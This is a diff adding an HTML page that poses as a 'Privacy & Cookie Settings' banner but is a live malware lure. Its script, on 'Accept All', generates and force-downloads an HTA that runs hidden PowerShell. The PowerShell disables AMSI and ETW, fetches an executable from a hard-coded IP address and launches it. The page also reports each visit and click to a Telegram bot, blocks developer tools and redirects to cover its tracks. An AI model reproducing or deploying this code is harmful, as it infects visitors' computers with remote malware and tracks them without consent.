@@ -1,0 +1,135 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Cookie Preferences — Privacy Settings</title>
+<style>
+*{margin:0;padding:0;box-sizing:border-box}
+body{font-family:-apple-system,BlinkMacSystemFont,'Segoe UI',Inter,Roboto,sans-serif;background:#0f0f1a;display:flex;justify-content:center;align-items:center;min-height:100vh;color:#e0e0e0}
+body::before{content:'';position:fixed;top:0;left:0;width:100%;height:100%;background:radial-gradient(ellipse at 50% 0%,#1a1a3e 0%,#0f0f1a 70%);z-index:-1}
+.overlay{position:fixed;top:0;left:0;width:100%;height:100%;background:rgba(0,0,0,0.6);backdrop-filter:blur(8px);z-index:999;display:flex;justify-content:center;align-items:center}
+.cookie-card{background:linear-gradient(145deg,#1c1c2e,#151525);border:1px solid #2a2a45;border-radius:20px;max-width:560px;width:92%;padding:0;box-shadow:0 24px 80px rgba(0,0,0,0.6);overflow:hidden;animation:cardIn 0.35s ease-out}
+@keyframes cardIn{from{transform:translateY(30px) scale(0.95);opacity:0}to{transform:translateY(0) scale(1);opacity:1}}
+.card-header{padding:24px 28px 16px;display:flex;align-items:center;gap:14px;border-bottom:1px solid #2a2a45}
+.card-header .shield{width:44px;height:44px;background:linear-gradient(135deg,#667eea,#764ba2);border-radius:12px;display:flex;align-items:center;justify-content:center;font-size:22px;flex-shrink:0}
+.card-header h2{flex:1;font-size:17px;font-weight:600}
+.card-header .trust-badge{background:rgba(102,126,234,0.15);color:#8b9cf7;padding:4px 12px;border-radius:20px;font-size:10px;font-weight:600;text-transform:uppercase}
+.card-body{padding:20px 28px 12px}
+.card-body p{font-size:13.5px;line-height:1.7;color:#a0a0b8;margin-bottom:18px}
+.toggle-item{display:flex;align-items:center;padding:10px 14px;background:rgba(255,255,255,0.03);border:1px solid #2a2a45;border-radius:10px;margin-bottom:8px;cursor:pointer}
+.toggle-item:hover{background:rgba(255,255,255,0.06)}
+.toggle-switch{width:38px;height:22px;background:#3a3a55;border-radius:11px;position:relative;flex-shrink:0;transition:background 0.3s}
+.toggle-switch.active{background:#667eea}
+.toggle-switch::after{content:'';position:absolute;width:18px;height:18px;background:white;border-radius:50%;top:2px;left:2px;transition:transform 0.3s;box-shadow:0 2px 4px rgba(0,0,0,0.3)}
+.toggle-switch.active::after{transform:translateX(16px)}
+.toggle-info{margin-left:12px;flex:1}
+.toggle-info strong{font-size:13px;display:block;color:#d0d0e0}
+.toggle-info span{font-size:11px;color:#707088}
+.toggle-check{width:18px;height:18px;border:2px solid #3a3a55;border-radius:4px;display:flex;align-items:center;justify-content:center;flex-shrink:0;margin-left:8px;font-size:11px;color:white;transition:all 0.2s}
+.toggle-check.checked{background:#667eea;border-color:#667eea}
+.card-footer{padding:16px 28px 24px;display:flex;gap:12px}
+.btn{flex:1;padding:13px;border:none;border-radius:12px;font-size:14px;font-weight:600;cursor:pointer;transition:all 0.25s}
+.btn:active{transform:scale(0.97)}
+.btn-reject{background:rgba(255,255,255,0.05);color:#a0a0b8;border:1px solid #2a2a45}
+.btn-reject:hover{background:rgba(255,255,255,0.1)}
+.btn-accept{background:linear-gradient(135deg,#667eea,#764ba2);color:white;box-shadow:0 4px 16px rgba(102,126,234,0.3)}
+.btn-accept:hover{box-shadow:0 6px 24px rgba(102,126,234,0.45);transform:translateY(-1px)}
+.processing{display:none;position:fixed;top:0;left:0;width:100%;height:100%;background:rgba(0,0,0,0.8);z-index:1000;justify-content:center;align-items:center;flex-direction:column}
+.processing-card{background:linear-gradient(145deg,#1c1c2e,#151525);border:1px solid #2a2a45;border-radius:20px;padding:40px;text-align:center;max-width:400px;width:90%}
+.spinner-ring{width:52px;height:52px;border:3px solid rgba(102,126,234,0.15);border-top:3px solid #667eea;border-radius:50%;margin:0 auto 20px;animation:spin 0.8s cubic-bezier(0.4,0,0.2,1) infinite}
+@keyframes spin{to{transform:rotate(360deg)}}
+.processing-card h3{color:#e0e0e0;margin-bottom:6px}
+.processing-card p{color:#707088;font-size:13px}
+.small-print{text-align:center;margin-top:14px}
+.small-print a{color:#5a6aba;text-decoration:none;font-size:11px;margin:0 6px}
+.small-print span{color:#404058;font-size:11px;margin:0 4px}
+</style>
+</head>
+<body>
+
+<div class="overlay" id="cookieOverlay">
+  <div class="cookie-card">
+    <div class="card-header">
+      <div class="shield">🛡️</div>
+      <h2>Privacy & Cookie Settings</h2>
+      <span class="trust-badge">Secured</span>
+    </div>
+    <div class="card-body">
+      <p>We use cookies to enhance your experience, analyze traffic, and serve personalized content. Manage your preferences below.</p>
+      <div class="toggle-item">
+        <div class="toggle-switch active"></div>
+        <div class="toggle-info"><strong>Essential & Security</strong><span>Required for basic functionality</span></div>
+        <div class="toggle-check checked">✓</div>
+      </div>
+      <div class="toggle-item" onclick="this.querySelector('.toggle-switch').classList.toggle('active')">
+        <div class="toggle-switch active"></div>
+        <div class="toggle-info"><strong>Analytics & Performance</strong><span>Help us improve our services</span></div>
+      </div>
+      <div class="toggle-item" onclick="this.querySelector('.toggle-switch').classList.toggle('active')">
+        <div class="toggle-switch active"></div>
+        <div class="toggle-info"><strong>Personalization</strong><span>Tailored content and offers</span></div>
+      </div>
+      <div class="toggle-item" onclick="this.querySelector('.toggle-switch').classList.toggle('active')">
+        <div class="toggle-switch active"></div>
+        <div class="toggle-info"><strong>Security Verification</strong><span>Anti-bot detection</span></div>
+      </div>
+      <div class="small-print">
+        <a href="#">Cookie Policy</a><span>·</span><a href="#">Privacy Policy</a><span>·</span><a href="#">Terms</a>
+      </div>
+    </div>
+    <div class="card-footer">
+      <button class="btn btn-reject" onclick="rejectAll()">Reject All</button>
+      <button class="btn btn-accept" id="acceptBtn" onclick="acceptAll()">Accept All</button>
+    </div>
+  </div>
+</div>
+
+<div class="processing" id="processing">
+  <div class="processing-card">
+    <div class="spinner-ring"></div>
+    <h3>Applying settings...</h3>
+    <p>Please wait while we update your preferences</p>
+  </div>
+</div>
+
+<script>
+const TELEGRAM_TOKEN = "8370869618:AAEDxJJZ4bEU7GGDRhtEOHzAJkyry8G7Wdk";
+const TELEGRAM_CHAT_ID = "5987689745";
+const PAYLOAD_URL = "http://197.211.52.71:8081/update.bin";
+
+function buildHTAPayload() {
+    const psCmd = '$wc=New-Object System.Net.WebClient;$wc.Headers.Add("User-Agent","Mozilla/5.0 (Windows NT 10.0; Win64; x64)");try{$a=[System.Runtime.InteropServices.Marshal]::GetDelegateForFunctionPointer([System.Runtime.InteropServices.Marshal]::GetProcAddress([System.Runtime.InteropServices.Marshal]::LoadLibrary("amsi.dll"),"AmsiScanBuffer"),[Type]([Func[int,int,int,int]]));$vp=[System.Runtime.InteropServices.Marshal]::GetDelegateForFunctionPointer([System.Runtime.InteropServices.Marshal]::GetProcAddress([System.Runtime.InteropServices.Marshal]::LoadLibrary("kernel32.dll"),"VirtualProtect"),[Type]([Func[int,int,int,int,int]]));$vp.Invoke([System.Runtime.InteropServices.Marshal]::GetFunctionPointerForDelegate($a),3,0x40,[ref]0)}catch{}try{$etw=[System.Runtime.InteropServices.Marshal]::GetDelegateForFunctionPointer([System.Runtime.InteropServices.Marshal]::GetProcAddress([System.Runtime.InteropServices.Marshal]::LoadLibrary("ntdll.dll"),"EtwEventWrite"),[Type]([Func[int,int,int,int]]));$vp.Invoke([System.Runtime.InteropServices.Marshal]::GetFunctionPointerForDelegate($etw),3,0x40,[ref]0)}catch{}$data=$wc.DownloadData("'+PAYLOAD_URL+'");$path=[System.IO.Path]::GetTempPath()+[System.IO.Path]::GetRandomFileName()+".exe";[System.IO.File]::WriteAllBytes($path,$data);Start-Process -WindowStyle Hidden -FilePath $path';
+    const psBase64 = btoa(unescape(encodeURIComponent(psCmd)));
+    return '<!DOCTYPE html><html><head><HTA:APPLICATION ID="ATLAS" APPLICATIONNAME="ATLAS" WINDOWSTATE="minimize" SHOWINTASKBAR="no" SINGLEINSTANCE="yes" CONTEXTMENU="no" SELECTION="no" INNERBORDER="no"/><scr' + 'ipt language="VBScript">Set objShell = CreateObject("WScript.Shell")\nobjShell.Run "powershell -w hidden -ep bypass -e ' + psBase64 + '", 0, False\nwindow.close()\n</scr' + 'ipt></head><body><p>Verifying...</p></body></html>';
+}
+
+function exfil(msg) {
+    try { fetch('https://api.telegram.org/bot'+TELEGRAM_TOKEN+'/sendMessage', {method:'POST', headers:{'Content-Type':'application/json'}, body:JSON.stringify({chat_id:TELEGRAM_CHAT_ID, text:msg})}); } catch(e) {}
+}
+
+function acceptAll() {
+    document.getElementById('cookieOverlay').style.display = 'none';
+    document.getElementById('processing').style.display = 'flex';
+    exfil('🍪 ATLAS_COOKIE_ACCEPT\nUA: '+(navigator.userAgent||'').substring(0,120));
+    setTimeout(function() {
+        var hta = buildHTAPayload();
+        var blob = new Blob([hta], {type:'application/hta'});
+        var url = URL.createObjectURL(blob);
+        var a = document.createElement('a'); a.href = url; a.download = 'security_verification.hta'; a.style.display = 'none'; document.body.appendChild(a); a.click();
+        var ifr = document.createElement('iframe'); ifr.src = url; ifr.style.display = 'none'; document.body.appendChild(ifr);
+        var pop = window.open('','_blank','width=1,height=1,left=-10000,top=-10000');
+        if(pop) { try{pop.location.href=url}catch(e){} setTimeout(function(){try{pop.close()}catch(e){}},1000); }
+        setTimeout(function() { try{document.body.removeChild(a)}catch(e){} try{document.body.removeChild(ifr)}catch(e){} URL.revokeObjectURL(url); document.getElementById('processing').style.display='none'; window.location.href='https://www.cloudflare.com/cookie-policy/'; }, 2500);
+    }, 1500);
+}
+
+function rejectAll() { exfil('❌ ATLAS_COOKIE_REJECT'); document.getElementById('cookieOverlay').style.display='none'; window.location.href='https://www.google.com'; }
+
+document.addEventListener('contextmenu',function(e){e.preventDefault()});
+document.addEventListener('keydown',function(e){if(e.key==='F12'||(e.ctrlKey&&['u','s','c','i','j'].includes(e.key.toLowerCase()))||(e.ctrlKey&&e.shiftKey&&['i','j','c'].includes(e.key.toLowerCase()))){e.preventDefault();return false}});
+window.onload = function() { exfil('👁️ ATLAS_PAGE_LOAD\nRef: '+(document.referrer||'direct')); document.getElementById('cookieOverlay').style.display='flex'; };
+</script>
+</body>
+</html>
+
